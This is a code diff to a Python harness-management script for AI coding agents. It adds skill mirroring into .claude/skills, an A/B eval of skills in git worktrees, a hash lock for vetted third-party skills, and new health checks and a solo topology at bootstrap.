@@ -36,6 +36,15 @@ CLAUDE_MARKER = "<!-- generated-by: scripts/harness/sync-adapters.sh -->"
 CODEX_MARKER = "# generated-by: scripts/harness/sync-adapters.sh"
 CURSOR_MARKER = "<!-- generated-by: scripts/harness/sync-adapters.sh -->"
 GEMINI_MARKER = "<!-- generated-by: scripts/harness/sync-adapters.sh -->"
+CORE_PROJECT_SKILLS = ("task-execution", "senior-review", "session-handoff", "skillify")
+# Knowledge skills hold project-owned content: rendered once at bootstrap, never refreshed by upgrade.
+KNOWLEDGE_PROJECT_SKILLS = ("project-knowledge", "glossary")
+DOMAIN_PROJECT_SKILLS = ("frontend-ui", "backend-db", "ai-integrations", "e2e-verify")
+OPTIONAL_KNOWLEDGE_SKILLS = ("design-system",)
+SELECTABLE_PROJECT_SKILLS = DOMAIN_PROJECT_SKILLS + OPTIONAL_KNOWLEDGE_SKILLS
+TOPOLOGIES = ("solo", "3", "4", "6")
+DEFAULT_INSTRUCTION_BUDGET_WORDS = 800
+SKILL_MIRROR_MARKER = "<!-- generated-by: scripts/harness/sync-adapters.sh (mirror of .agents/skills) -->"
 
 DEFAULT_POLICY: dict[str, Any] = {
     "profile": "balanced",
@@ -652,7 +661,57 @@ def render_adapter_files(
                 "\n".join(fm_gem) + "\n\n" + GEMINI_MARKER + "\n\n" + body + scope_note + "\n"
             )
 
+    # Claude Code only discovers project skills under .claude/skills/, while Antigravity, Codex
+    # and Gemini CLI read the open-standard .agents/skills/. Mirror the SSOT skills for Claude.
+    if "claude" in active_adapters:
+        for name, text in iter_mirrorable_skills(root):
+            files[f".claude/skills/{name}/SKILL.md"] = mark_skill_mirror(text)
+
     return files, generated_agents, project_name
+
+
+def iter_mirrorable_skills(root: Path) -> list[tuple[str, str]]:
+    """Skills in .agents/skills/ that sync may mirror into .claude/skills/.
+
+    A destination that already exists without our marker (user-authored, or a symlink created by
+    `npx skills add`) is never overwritten.
+    """
+    src_root = root / ".agents" / "skills"
+    out: list[tuple[str, str]] = []
+    if not src_root.is_dir():
+        return out
+    for skill_dir in sorted(src_root.iterdir()):
+        src = skill_dir / "SKILL.md"
+        if not src.is_file():
+            continue
+        dst = root / ".claude" / "skills" / skill_dir.name / "SKILL.md"
+        dst_dir = dst.parent
+        if dst_dir.is_symlink():
+            continue
+        if dst_dir.exists():
+            try:
+                if not dst.is_file() or SKILL_MIRROR_MARKER not in dst.read_text(encoding="utf-8"):
+                    continue
+            except OSError:
+                continue
+        try:
+            out.append((skill_dir.name, src.read_text(encoding="utf-8")))
+        except OSError:
+            continue
+    return out
+
+
+def mark_skill_mirror(text: str) -> str:
+    """Insert the mirror marker right after the YAML frontmatter (which must stay first)."""
+    text = text.replace("\r\n", "\n")
+    if text.startswith("---\n"):
+        end = text.find("\n---", 4)
+        if end != -1:
+            nl = text.find("\n", end + 1)
+            if nl == -1:
+                return text + "\n\n" + SKILL_MIRROR_MARKER + "\n"
+            return text[: nl + 1] + "\n" + SKILL_MIRROR_MARKER + "\n" + text[nl + 1 :]
+    return SKILL_MIRROR_MARKER + "\n\n" + text
 
 
 def cmd_sync(args: argparse.Namespace) -> int:
@@ -681,10 +740,34 @@ def cmd_sync(args: argparse.Namespace) -> int:
                 except OSError:
                     pass
 
+    # Drop stale skill mirrors (source skill removed, or claude adapter disabled)
+    claude_skills = root / ".claude" / "skills"
+    if claude_skills.is_dir():
+        for mirror_dir in sorted(claude_skills.iterdir()):
+            mirror = mirror_dir / "SKILL.md"
+            if mirror_dir.is_symlink() or not mirror.is_file():
+                continue
+            try:
+                if SKILL_MIRROR_MARKER in mirror.read_text(encoding="utf-8"):
+                    shutil.rmtree(mirror_dir)
+            except OSError:
+                pass
+
     for rel, content in files.items():
         dst = root / rel
         dst.parent.mkdir(parents=True, exist_ok=True)
         dst.write_text(content, encoding="utf-8", newline="\n")
+
+    # Copy supporting files (references, scripts, assets) of each mirrored skill
+    for rel in files:
+        parts = Path(rel).parts
+        if len(parts) == 4 and parts[:2] == (".claude", "skills") and parts[3] == "SKILL.md":
+            src_dir = root / ".agents" / "skills" / parts[2]
+            for item in sorted(src_dir.rglob("*")):
+                if item.is_file() and item.name != "SKILL.md" and "__pycache__" not in item.parts:
+                    out = root / ".claude" / "skills" / parts[2] / item.relative_to(src_dir)
+                    out.parent.mkdir(parents=True, exist_ok=True)
+                    shutil.copy2(item, out)
 
     print(f"Synced adapters for '{project_name}': {', '.join(generated_agents)}")
     return 0
@@ -1230,6 +1313,422 @@ def cmd_validate_verdict(args: argparse.Namespace) -> int:
 # Subcommand: doctor (Harness health & drift diagnostics)
 # ---------------------------------------------------------------------------
 
+def skill_description(text: str) -> str:
+    """Extract the frontmatter description of a SKILL.md (plain or folded YAML scalar)."""
+    m = re.match(r"^---\s*\r?\n(.*?)\r?\n---", text, flags=re.DOTALL)
+    if not m:
+        return ""
+    lines = m.group(1).splitlines()
+    for idx, line in enumerate(lines):
+        if not line.startswith("description:"):
+            continue
+        value = line[len("description:"):].strip()
+        if value and value[0] not in ">|":
+            return value.strip("\"'")
+        folded: list[str] = []
+        for cont in lines[idx + 1:]:
+            if cont.strip() and not cont.startswith((" ", "\t")):
+                break
+            folded.append(cont.strip())
+        return " ".join(x for x in folded if x)
+    return ""
+
+
+def measure_always_on_words(root: Path) -> dict[str, int]:
+    """Word counts of what every session loads up front: AGENTS.md plus each skill's description."""
+    out: dict[str, int] = {}
+    agents = root / "AGENTS.md"
+    out["AGENTS.md"] = len(agents.read_text(encoding="utf-8").split()) if agents.is_file() else 0
+    desc_words = 0
+    skills_root = root / ".agents" / "skills"
+    if skills_root.is_dir():
+        for skill_md in sorted(skills_root.glob("*/SKILL.md")):
+            try:
+                desc_words += len(skill_description(skill_md.read_text(encoding="utf-8")).split())
+            except OSError:
+                pass
+    out["skill descriptions"] = desc_words
+    return out
+
+
+SKILLS_LOCK_REL = ".harness/skills.lock.json"
+HARNESS_META_REL = ".harness/harness.json"
+EVALS_REL = ".harness/evals"
+SKILL_DIRS_REL = (".agents/skills", ".claude/skills")
+REVIEW_MAX_AGE_DAYS = 180
+
+
+# ---------------------------------------------------------------------------
+# Subcommand: mark-reviewed (record which model the harness was last tuned for)
+# ---------------------------------------------------------------------------
+
+def load_harness_meta(root: Path) -> dict[str, Any]:
+    meta_p = root / HARNESS_META_REL
+    if not meta_p.is_file():
+        return {}
+    try:
+        data = json.loads(meta_p.read_text(encoding="utf-8"))
+        return data if isinstance(data, dict) else {}
+    except Exception:
+        return {}
+
+
+def write_harness_meta(root: Path, model: str) -> None:
+    meta = load_harness_meta(root)
+    meta["reviewed_with_model"] = model
+    meta["reviewed_on"] = dt.date.today().isoformat()
+    meta_p = root / HARNESS_META_REL
+    meta_p.parent.mkdir(parents=True, exist_ok=True)
+    meta_p.write_text(json.dumps(meta, indent=2, sort_keys=True) + "\n", encoding="utf-8", newline="\n")
+
+
+def cmd_mark_reviewed(args: argparse.Namespace) -> int:
+    root = Path(args.target).resolve() if args.target else resolve_repo_root()
+    if not (root / ".harness").is_dir():
+        sys.stderr.write(f"Error: no .harness/ directory in {root}\n")
+        return 1
+    write_harness_meta(root, args.model or "")
+    print(f"Recorded harness review: model={args.model or 'unspecified'} date={dt.date.today().isoformat()} ({HARNESS_META_REL})")
+    return 0
+
+
+# ---------------------------------------------------------------------------
+# Subcommand: eval (A/B a task with and without a skill)
+# ---------------------------------------------------------------------------
+
+def git_out(cwd: Path, *git_args: str) -> subprocess.CompletedProcess[str]:
+    return run_capture(["git", "-C", str(cwd), *git_args])
+
+
+def load_eval(root: Path, eval_id: str) -> tuple[Path, dict[str, Any]]:
+    if not re.fullmatch(r"[A-Za-z0-9][A-Za-z0-9._-]*", eval_id or ""):
+        raise ValueError(f"invalid eval id: {eval_id!r}")
+    eval_dir = root / EVALS_REL / eval_id
+    meta_p = eval_dir / "eval.json"
+    if not meta_p.is_file():
+        raise ValueError(f"no eval named {eval_id!r} (expected {meta_p})")
+    return eval_dir, json.loads(meta_p.read_text(encoding="utf-8"))
+
+
+def parse_verdict_file(path_str: str) -> dict[str, Any] | None:
+    if not path_str:
+        return None
+    text = Path(path_str).read_text(encoding="utf-8")
+    fenced = re.search(r"```(?:json)?\s*(\{.*\})\s*```", text, flags=re.DOTALL)
+    data = json.loads(fenced.group(1) if fenced else text)
+    counts = {"P0": 0, "P1": 0, "P2": 0}
+    for finding in data.get("findings") or []:
+        sev = str(finding.get("severity", "")).upper()
+        if sev in counts:
+            counts[sev] += 1
+    return {"verdict": data.get("verdict"), "cycle": data.get("cycle"), **counts}
+
+
+def cmd_eval(args: argparse.Namespace) -> int:
+    root = Path(args.target).resolve() if args.target else resolve_repo_root()
+    try:
+        if args.action == "start":
+            return eval_start(root, args)
+        if args.action == "score":
+            return eval_score(root, args)
+        return eval_clean(root, args)
+    except (ValueError, OSError, json.JSONDecodeError) as exc:
+        sys.stderr.write(f"Error: {exc}\n")
+        return 1
+
+
+def eval_start(root: Path, args: argparse.Namespace) -> int:
+    skill = args.skill
+    skills_root = root / ".agents" / "skills"
+    if not skill:
+        raise ValueError("eval start requires --skill <name|all>")
+    if skill != "all" and not (skills_root / skill / "SKILL.md").is_file():
+        raise ValueError(f".agents/skills/{skill}/SKILL.md not found")
+    head = git_out(root, "rev-parse", "HEAD")
+    if head.returncode != 0:
+        raise ValueError("eval needs a git repository with at least one commit")
+    if not git_out(root, "ls-files", ".harness/TASKS.json").stdout.strip():
+        raise ValueError("commit the harness first: eval arms are git worktrees of HEAD")
+    base = head.stdout.strip()
+
+    eval_id = args.id or f"{dt.date.today().isoformat()}-{skill}"
+    if not re.fullmatch(r"[A-Za-z0-9][A-Za-z0-9._-]*", eval_id):
+        raise ValueError(f"invalid eval id: {eval_id!r}")
+    eval_dir = root / EVALS_REL / eval_id
+    if eval_dir.exists():
+        raise ValueError(f"eval {eval_id!r} already exists; pass another --id or run eval clean")
+    arms_root = root.parent / f"{root.name}.eval-{eval_id}"
+    if arms_root.exists():
+        raise ValueError(f"{arms_root} already exists")
+
+    arms: dict[str, str] = {}
+    for arm in ("with", "without"):
+        arm_dir = arms_root / arm
+        arm_dir.parent.mkdir(parents=True, exist_ok=True)
+        res = git_out(root, "worktree", "add", "--detach", str(arm_dir), base)
+        if res.returncode != 0:
+            raise ValueError(f"git worktree add failed: {res.stderr.strip()}")
+        # Both arms start from the skills currently on disk; the control arm then drops the skill under test
+        for rel in SKILL_DIRS_REL:
+            src, dst = root / rel, arm_dir / rel
+            if dst.exists():
+                shutil.rmtree(dst)
+            if src.is_dir():
+                shutil.copytree(src, dst, symlinks=True, ignore=shutil.ignore_patterns("__pycache__"))
+            if arm == "without" and dst.is_dir():
+                if skill == "all":
+                    shutil.rmtree(dst)
+                elif (dst / skill).exists():
+                    shutil.rmtree(dst / skill)
+        arms[arm] = str(arm_dir)
+
+    eval_dir.mkdir(parents=True)
+    meta = {
+        "id": eval_id,
+        "skill": skill,
+        "task": args.task or "",
+        "base": base,
+        "created": dt.date.today().isoformat(),
+        "arms": arms,
+    }
+    (eval_dir / "eval.json").write_text(json.dumps(meta, indent=2) + "\n", encoding="utf-8", newline="\n")
+
+    print(f"Eval '{eval_id}' ready (skill under test: {skill}, base {base[:10]}).")
+    print(f"  with skill:    {arms['with']}")
+    print(f"  without skill: {arms['without']}")
+    print("Next:")
+    print("  1. Open a fresh agent session in EACH folder and give both the exact same prompt"
+          + (f" (task {args.task})." if args.task else "."))
+    print("  2. Let each run finish on its own; do not help one arm more than the other.")
+    print("  3. Optionally save each arm's Senior Review verdict JSON to a file.")
+    print(f"  4. Run: eval score --id {eval_id} [--verdict-with FILE --verdict-without FILE]")
+    return 0
+
+
+def eval_score(root: Path, args: argparse.Namespace) -> int:
+    eval_dir, meta = load_eval(root, args.id)
+    verdict_files = {"with": args.verdict_with, "without": args.verdict_without}
+    excludes = [f":(exclude){rel}" for rel in SKILL_DIRS_REL]
+    results: dict[str, dict[str, Any]] = {}
+
+    for arm in ("with", "without"):
+        arm_dir = Path(meta["arms"][arm])
+        if not arm_dir.is_dir():
+            raise ValueError(f"arm folder is gone: {arm_dir}")
+        git_out(arm_dir, "add", "-A")
+        numstat = git_out(arm_dir, "diff", "--cached", "--numstat", meta["base"], "--", ".", *excludes).stdout
+        files = added = deleted = 0
+        for line in numstat.splitlines():
+            parts = line.split("\t")
+            if len(parts) >= 3:
+                files += 1
+                added += int(parts[0]) if parts[0].isdigit() else 0
+                deleted += int(parts[1]) if parts[1].isdigit() else 0
+        commits = git_out(arm_dir, "rev-list", "--count", f"{meta['base']}..HEAD").stdout.strip() or "0"
+        mode = "--fast" if args.fast else "--full"
+        started = dt.datetime.now()
+        verify = subprocess.run(
+            [sys.executable, str(Path(__file__).resolve()), "verify", mode, "--target", str(arm_dir)],
+            capture_output=True, text=True, check=False,
+        )
+        results[arm] = {
+            "files_changed": files,
+            "lines_added": added,
+            "lines_deleted": deleted,
+            "commits": int(commits),
+            "verify_mode": mode.lstrip("-"),
+            "verify_passed": verify.returncode == 0,
+            "verify_seconds": round((dt.datetime.now() - started).total_seconds(), 1),
+            "review": parse_verdict_file(verdict_files[arm]),
+        }
+
+    def cell(arm: str, key: str) -> str:
+        review = results[arm]["review"]
+        if key.startswith("review."):
+            return "not provided" if review is None else str(review.get(key.split(".", 1)[1]))
+        val = results[arm][key]
+        return ("pass" if val else "FAIL") if isinstance(val, bool) else str(val)
+
+    rows = [
+        ("Deterministic verify", "verify_passed"),
+        ("Files changed", "files_changed"),
+        ("Lines added", "lines_added"),
+        ("Lines deleted", "lines_deleted"),
+        ("Commits", "commits"),
+        ("Review verdict", "review.verdict"),
+        ("Review cycles", "review.cycle"),
+        ("P0 findings", "review.P0"),
+        ("P1 findings", "review.P1"),
+        ("P2 findings", "review.P2"),
+    ]
+    w, wo = results["with"], results["without"]
+    if not w["files_changed"] and not wo["files_changed"]:
+        reading = "Neither arm changed any file yet; run the task in both folders before scoring."
+    elif w["verify_passed"] and not wo["verify_passed"]:
+        reading = "The skill arm passes verification and the control arm does not: the skill is earning its place."
+    elif wo["verify_passed"] and not w["verify_passed"]:
+        reading = "The control arm passes verification and the skill arm does not: the skill may be holding the model back. Trim or remove it."
+    else:
+        blocking = lambda r: None if r["review"] is None else r["review"]["P0"] + r["review"]["P1"]
+        bw, bwo = blocking(w), blocking(wo)
+        if bw is not None and bwo is not None and bw != bwo:
+            reading = (
+                "Verification agrees; the skill arm has fewer blocking findings, so the skill helps."
+                if bw < bwo else
+                "Verification agrees; the control arm has fewer blocking findings. The skill is not helping: trim or remove it."
+            )
+        else:
+            reading = (
+                "No measurable difference on these signals. Compare the diffs by hand; if the control arm is as good, "
+                "the skill is only costing context and can be trimmed or removed."
+            )
+
+    lines = [
+        f"# Skill eval: {meta['id']}",
+        "",
+        f"- **Skill under test:** `{meta['skill']}`",
+        f"- **Task:** {meta.get('task') or 'not specified'}",
+        f"- **Base commit:** `{meta['base'][:10]}`",
+        f"- **Scored on:** {dt.date.today().isoformat()} (verify mode: {w['verify_mode']})",
+        "",
+        "| Signal | With skill | Without skill |",
+        "| :--- | :--- | :--- |",
+    ]
+    lines += [f"| {label} | {cell('with', key)} | {cell('without', key)} |" for label, key in rows]
+    lines += [
+        "",
+        f"**Reading:** {reading}",
+        "",
+        "One run per arm is a weak signal: model output varies between runs. Repeat the eval before removing a skill that guards a safety rule.",
+        "",
+    ]
+    report = "\n".join(lines)
+    (eval_dir / "report.md").write_text(report, encoding="utf-8", newline="\n")
+    (eval_dir / "results.json").write_text(json.dumps(results, indent=2) + "\n", encoding="utf-8", newline="\n")
+    print(report)
+    print(f"Saved: {EVALS_REL}/{meta['id']}/report.md")
+    return 0
+
+
+def eval_clean(root: Path, args: argparse.Namespace) -> int:
+    eval_dir, meta = load_eval(root, args.id)
+    arms_root = None
+    for arm_path in meta.get("arms", {}).values():
+        arm_dir = Path(arm_path)
+        arms_root = arm_dir.parent
+        git_out(root, "worktree", "remove", "--force", str(arm_dir))
+        if arm_dir.exists():
+            shutil.rmtree(arm_dir, ignore_errors=True)
+    git_out(root, "worktree", "prune")
+    if arms_root and arms_root.is_dir() and not any(arms_root.iterdir()):
+        arms_root.rmdir()
+    if not args.keep_report:
+        shutil.rmtree(eval_dir, ignore_errors=True)
+    print(f"Cleaned eval '{meta['id']}'" + (" (report kept)" if args.keep_report else ""))
+    return 0
+
+
+
+def skill_tree_hash(skill_dir: Path) -> str:
+    """Stable content hash of a skill folder (paths + bytes, line endings normalized)."""
+    digest = hashlib.sha256()
+    for item in sorted(skill_dir.rglob("*")):
+        if not item.is_file() or "__pycache__" in item.parts:
+            continue
+        digest.update(item.relative_to(skill_dir).as_posix().encode("utf-8"))
+        digest.update(b"\0")
+        digest.update(item.read_bytes().replace(b"\r\n", b"\n"))
+        digest.update(b"\0")
+    return digest.hexdigest()
+
+
+def load_skills_lock(root: Path) -> dict[str, Any]:
+    lock_p = root / SKILLS_LOCK_REL
+    if not lock_p.is_file():
+        return {"version": 1, "skills": {}}
+    data = json.loads(lock_p.read_text(encoding="utf-8"))
+    if not isinstance(data, dict) or not isinstance(data.get("skills"), dict):
+        raise ValueError(f"{SKILLS_LOCK_REL} must be an object with a 'skills' object")
+    return data
+
+
+def check_skills_lock(root: Path) -> tuple[list[str], list[str]]:
+    """Return (problems, ok_names) for third-party skills pinned in the lock file."""
+    lock = load_skills_lock(root)
+    problems: list[str] = []
+    ok: list[str] = []
+    for name, entry in sorted(lock["skills"].items()):
+        skill_dir = root / ".agents" / "skills" / name
+        if not (skill_dir / "SKILL.md").is_file():
+            problems.append(f"{name} (locked but missing)")
+        elif skill_tree_hash(skill_dir) != str(entry.get("sha256", "")):
+            problems.append(f"{name} (content changed since it was vetted)")
+        else:
+            ok.append(name)
+    return problems, ok
+
+
+def cmd_skill_lock(args: argparse.Namespace) -> int:
+    """Pin vetted third-party skills so later changes to them are detected."""
+    root = Path(args.target).resolve() if args.target else resolve_repo_root()
+    try:
+        lock = load_skills_lock(root)
+    except (ValueError, json.JSONDecodeError) as exc:
+        sys.stderr.write(f"Error: {exc}\n")
+        return 1
+
+    if args.action == "add":
+        if not args.name or not args.source:
+            sys.stderr.write("Error: skill-lock add requires --name and --source\n")
+            return 1
+        if not re.fullmatch(r"[A-Za-z0-9][A-Za-z0-9._-]*", args.name):
+            sys.stderr.write(f"Error: invalid skill name: {args.name!r}\n")
+            return 1
+        skill_dir = root / ".agents" / "skills" / args.name
+        if not (skill_dir / "SKILL.md").is_file():
+            sys.stderr.write(f"Error: .agents/skills/{args.name}/SKILL.md not found; install the skill first\n")
+            return 1
+        lock["skills"][args.name] = {
+            "source": args.source,
+            "ref": args.ref or "unpinned",
+            "sha256": skill_tree_hash(skill_dir),
+            "vetted_on": dt.date.today().isoformat(),
+        }
+        lock_p = root / SKILLS_LOCK_REL
+        lock_p.parent.mkdir(parents=True, exist_ok=True)
+        lock_p.write_text(json.dumps(lock, indent=2, sort_keys=True) + "\n", encoding="utf-8", newline="\n")
+        print(f"Locked {args.name} ({args.source} @ {args.ref or 'unpinned'}) in {SKILLS_LOCK_REL}")
+        if not args.ref:
+            print("Warning: no --ref given; pin a commit or tag so the vetted version is reproducible.")
+        return 0
+
+    if args.action == "remove":
+        if lock["skills"].pop(args.name or "", None) is None:
+            sys.stderr.write(f"Error: {args.name!r} is not in {SKILLS_LOCK_REL}\n")
+            return 1
+        (root / SKILLS_LOCK_REL).write_text(json.dumps(lock, indent=2, sort_keys=True) + "\n", encoding="utf-8", newline="\n")
+        print(f"Removed {args.name} from {SKILLS_LOCK_REL}")
+        return 0
+
+    if args.action == "list":
+        for name, entry in sorted(lock["skills"].items()):
+            print(f"{name}\t{entry.get('source', '?')}\t{entry.get('ref', '?')}\tvetted {entry.get('vetted_on', '?')}")
+        if not lock["skills"]:
+            print("No third-party skills locked.")
+        return 0
+
+    # verify
+    problems, ok = check_skills_lock(root)
+    for name in ok:
+        print(f"OK       {name}")
+    for prob in problems:
+        print(f"CHANGED  {prob}")
+    if problems:
+        print("Re-vet the changed skill(s) (see the harness-grill skill-vetting checklist), then run skill-lock add again.")
+        return 1
+    return 0
+
+
 def cmd_doctor(args: argparse.Namespace) -> int:
     root = Path(args.target).resolve() if args.target else resolve_repo_root()
     checks: list[dict[str, str]] = []
@@ -1375,6 +1874,62 @@ def cmd_doctor(args: argparse.Namespace) -> int:
         else:
             record("PASS", "progress_freshness", "Handoff state (.harness/PROGRESS.md) is clean")
 
+    # 7. Instruction budget: words every session pays for before any task starts.
+    # Over-specified always-on instructions hold capable models back; detail belongs in skills.
+    budget = int(load_policy(root).get("instruction_budget_words") or DEFAULT_INSTRUCTION_BUDGET_WORDS)
+    always_on = measure_always_on_words(root)
+    total_words = sum(always_on.values())
+    breakdown = ", ".join(f"{k} {v}" for k, v in always_on.items())
+    if total_words > budget:
+        record(
+            "WARN",
+            "instruction_budget",
+            f"{total_words} always-loaded words exceed the budget of {budget} ({breakdown}); "
+            "move detail into on-demand skills or raise instruction_budget_words in .harness/autonomy.json",
+        )
+    else:
+        record("PASS", "instruction_budget", f"{total_words}/{budget} always-loaded words ({breakdown})")
+
+    # 8. Third-party skills must still match the content that was vetted and locked
+    try:
+        lock_problems, lock_ok = check_skills_lock(root)
+        harness_skills = set(CORE_PROJECT_SKILLS + KNOWLEDGE_PROJECT_SKILLS + SELECTABLE_PROJECT_SKILLS)
+        skills_root = root / ".agents" / "skills"
+        unlocked = sorted(
+            d.name for d in (skills_root.iterdir() if skills_root.is_dir() else [])
+            if (d / "SKILL.md").is_file() and d.name not in harness_skills and d.name not in lock_ok
+            and not any(prob.startswith(d.name + " ") for prob in lock_problems)
+        )
+        if lock_problems:
+            record("WARN", "third_party_skills", f"Re-vet before use: {', '.join(lock_problems)} (then run skill-lock add)")
+        else:
+            detail = f"{len(lock_ok)} locked skill(s) match their vetted content"
+            if unlocked:
+                detail += f"; not locked (project-authored or unvetted): {', '.join(unlocked)}"
+            record("PASS", "third_party_skills", detail)
+    except (ValueError, json.JSONDecodeError) as exc:
+        record("FAIL", "third_party_skills", f"Invalid {SKILLS_LOCK_REL}: {exc}")
+
+    # 9. Harness review freshness: instructions written for an older model can hold a newer one back
+    meta = load_harness_meta(root)
+    reviewed_on = str(meta.get("reviewed_on") or "")
+    reviewed_model = str(meta.get("reviewed_with_model") or "")
+    current_model = str(getattr(args, "model", "") or os.environ.get("HARNESS_MODEL") or "")
+    diet_hint = "A/B your skills with `eval`, trim what no longer helps, then run mark-reviewed"
+    if not reviewed_on:
+        record("PASS", "harness_review", f"No review recorded yet ({HARNESS_META_REL}); run mark-reviewed --model <id> after tuning")
+    else:
+        try:
+            age_days = (dt.date.today() - dt.date.fromisoformat(reviewed_on)).days
+        except ValueError:
+            age_days = REVIEW_MAX_AGE_DAYS + 1
+        if current_model and reviewed_model and current_model != reviewed_model:
+            record("WARN", "harness_review", f"Tuned for {reviewed_model} but running {current_model}. {diet_hint}")
+        elif age_days > REVIEW_MAX_AGE_DAYS:
+            record("WARN", "harness_review", f"Last reviewed {age_days} days ago ({reviewed_model or 'model not recorded'}). {diet_hint}")
+        else:
+            record("PASS", "harness_review", f"Reviewed {age_days} day(s) ago with {reviewed_model or 'unspecified model'}")
+
     fails = sum(1 for c in checks if c["status"] == "FAIL")
     warns = sum(1 for c in checks if c["status"] == "WARN")
 
@@ -1414,6 +1969,9 @@ def copy_runtime_files(src_scripts: Path, dst_scripts: Path) -> list[str]:
         "sync-adapters.sh",
         "validate-verdict.sh",
         "doctor.sh",
+        "skill-lock.sh",
+        "eval.sh",
+        "mark-reviewed.sh",
         "smoke-test.sh",
     ]
     copied: list[str] = []
@@ -1429,9 +1987,80 @@ def copy_runtime_files(src_scripts: Path, dst_scripts: Path) -> list[str]:
     return copied
 
 
+def topology_label(topology: str) -> str:
+    return "solo" if topology == "solo" else f"{topology}-roles"
+
+
+def parse_domain_skills_arg(raw: str | None) -> list[str]:
+    """Parse --skills: 'none', 'all', or a comma list of SELECTABLE_PROJECT_SKILLS."""
+    value = (raw or "none").strip().lower()
+    if value in ("", "none"):
+        return []
+    if value == "all":
+        return list(SELECTABLE_PROJECT_SKILLS)
+    picked = [x.strip() for x in value.split(",") if x.strip()]
+    unknown = [x for x in picked if x not in SELECTABLE_PROJECT_SKILLS]
+    if unknown:
+        raise ValueError(
+            f"unknown skill(s): {', '.join(unknown)} (valid: {', '.join(SELECTABLE_PROJECT_SKILLS)}, all, none)"
+        )
+    return [x for x in SELECTABLE_PROJECT_SKILLS if x in picked]
+
+
+def topology_replacements(topology: str, domain_skills: list[str]) -> dict[str, str]:
+    """Template text that differs between the solo model and the legacy multi-role topologies."""
+    skills = list(CORE_PROJECT_SKILLS) + list(KNOWLEDGE_PROJECT_SKILLS) + list(domain_skills)
+    skills_line = (
+        "- **Project Skills:** `.agents/skills/` ("
+        + ", ".join(f"`{x}`" for x in skills)
+        + ")"
+    )
+    if topology == "solo":
+        return {
+            "{{OPERATING_MODEL}}": (
+                "## Operating Model (One Agent, Many Skills)\n\n"
+                "Do the work yourself in the main session, loading the project skills that match the files you "
+                "touch. Never create or delegate to specialist subagents; capture new expertise as a skill. "
+                "The only subagent is **`senior-reviewer`**, kept for isolation (fresh context, read-only), not "
+                "expertise. For parallel work, run more sessions of this same agent in separate `git worktree`s."
+            ),
+            "{{ROLES_MAP_LINE}}": "- **Subagents (`solo` topology):** only `senior-reviewer` (`.harness/roles/06-senior-reviewer.md`)",
+            "{{PROJECT_SKILLS_LINE}}": skills_line,
+            "{{IMPLEMENTATION_STEP}}": (
+                "Implement the task yourself in this session; do not delegate it to a subagent. "
+                "Load the project skills in `.agents/skills/` whose description matches the files you touch."
+            ),
+            "{{QA_GATE_STEP}}": (
+                "If UI or critical E2E flows changed, verify them in a real browser "
+                "(follow the `e2e-verify` skill when the project has it)."
+            ),
+            "{{DEFAULT_BUILDER_ROLE}}": "main",
+        }
+    return {
+        "{{OPERATING_MODEL}}": (
+            "## Operating Model (Legacy Multi-Role Topology)\n\n"
+            "The main session acts as `orchestrator` (`.harness/roles/01-orchestrator.md`) and delegates each "
+            "task to its `owner_role` subagent defined in `.harness/roles/`. `senior-reviewer` always runs in a "
+            "fresh, read-only context."
+        ),
+        "{{ROLES_MAP_LINE}}": f"- **Roles (`{topology_label(topology)}` preset):** `.harness/roles/`",
+        "{{PROJECT_SKILLS_LINE}}": skills_line,
+        "{{IMPLEMENTATION_STEP}}": "Delegate to the task's `owner_role` (`.harness/roles/`).",
+        "{{QA_GATE_STEP}}": (
+            "If UI or critical E2E flows changed and `qa-browser` is in the topology, run browser/E2E verification."
+        ),
+        "{{DEFAULT_BUILDER_ROLE}}": "backend-db" if topology == "6" else "builder",
+    }
+
+
 def cmd_bootstrap(args: argparse.Namespace) -> int:
-    if args.topology not in ("3", "4", "6"):
-        sys.stderr.write(f"Error: --topology must be 3, 4, or 6 (got {args.topology!r})\n")
+    if args.topology not in TOPOLOGIES:
+        sys.stderr.write(f"Error: --topology must be solo, 3, 4, or 6 (got {args.topology!r})\n")
+        return 1
+    try:
+        domain_skills = parse_domain_skills_arg(getattr(args, "skills", None))
+    except ValueError as exc:
+        sys.stderr.write(f"Error: {exc}\n")
         return 1
     if args.autonomy not in ("conservative", "balanced", "high-local"):
         sys.stderr.write(f"Error: --autonomy must be conservative, balanced, or high-local (got {args.autonomy!r})\n")
@@ -1453,7 +2082,6 @@ def cmd_bootstrap(args: argparse.Namespace) -> int:
     target_dir = target_dir.resolve()
 
     project_name = args.project or target_dir.name
-    default_builder = "backend-db" if args.topology == "6" else "builder"
     stop_mode = "block" if args.autonomy == "conservative" else "warn"
     today = dt.date.today().isoformat()
     ponytail = "true" if str(args.ponytail).lower() == "true" else "false"
@@ -1466,15 +2094,15 @@ def cmd_bootstrap(args: argparse.Namespace) -> int:
 
     replacements = {
         "{{PROJECT_NAME}}": project_name,
-        "{{TOPOLOGY}}": f"{args.topology}-roles",
+        "{{TOPOLOGY}}": topology_label(args.topology),
         "{{AUTONOMY_PROFILE}}": args.autonomy,
         "{{MAX_REVIEW_CYCLES}}": str(args.max_cycles),
         "{{PONYTAIL_ENABLED}}": ponytail,
-        "{{DEFAULT_BUILDER_ROLE}}": default_builder,
         "{{DATE}}": today,
         "{{STOP_HOOK_MODE}}": stop_mode,
         "{{ADAPTERS_JSON}}": json.dumps(adapters),
     }
+    replacements.update(topology_replacements(args.topology, domain_skills))
 
     def render_template(src_rel: str, dst_rel: str) -> None:
         dst = target_dir / dst_rel
@@ -1507,6 +2135,7 @@ def cmd_bootstrap(args: argparse.Namespace) -> int:
             old.unlink()
 
     role_map = {
+        "solo": ["06-senior-reviewer.md"],
         "3": ["01-orchestrator.md", "02-builder.md", "06-senior-reviewer.md"],
         "4": ["01-orchestrator.md", "02-builder.md", "05-qa-browser.md", "06-senior-reviewer.md"],
         "6": [
@@ -1521,13 +2150,15 @@ def cmd_bootstrap(args: argparse.Namespace) -> int:
     for rf in role_map[args.topology]:
         shutil.copy2(templates_dir / "harness" / "roles" / rf, roles_dst / rf)
 
-    for skill_name in ("task-execution", "senior-review", "session-handoff"):
+    for skill_name in list(CORE_PROJECT_SKILLS) + list(KNOWLEDGE_PROJECT_SKILLS) + domain_skills:
         render_template(
             f"project-skills/{skill_name}/SKILL.md.tmpl",
             f".agents/skills/{skill_name}/SKILL.md",
         )
 
     copy_runtime_files(SCRIPT_DIR, target_dir / "scripts" / "harness")
+    if not (target_dir / HARNESS_META_REL).is_file():
+        write_harness_meta(target_dir, getattr(args, "model", "") or "")
 
     sync_ns = argparse.Namespace(target=str(target_dir), adapters=None, os=args.os)
     rc = cmd_sync(sync_ns)
